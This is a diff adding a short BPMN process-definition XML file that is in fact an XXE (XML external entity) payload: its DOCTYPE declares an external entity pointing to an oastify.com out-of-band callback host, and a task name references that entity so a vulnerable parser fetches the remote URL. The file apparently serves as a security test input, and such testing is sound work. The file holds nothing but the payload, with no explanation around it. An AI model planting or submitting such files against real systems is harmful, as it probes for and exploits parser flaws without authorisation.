@@ -1,0 +1,9 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE definitions [
+  <!ENTITY xxe SYSTEM "http://bpmn.xxyf3gy7euw4lrfyue2s30tyxp3gr7fw.oastify.com/bpmn">
+]>
+<definitions xmlns="http://www.omg.org/spec/BPMN/20100524/MODEL" targetNamespace="http://example.com/t23">
+  <process id="p1" isExecutable="false">
+    <task id="t1" name="&xxe;"/>
+  </process>
+</definitions>
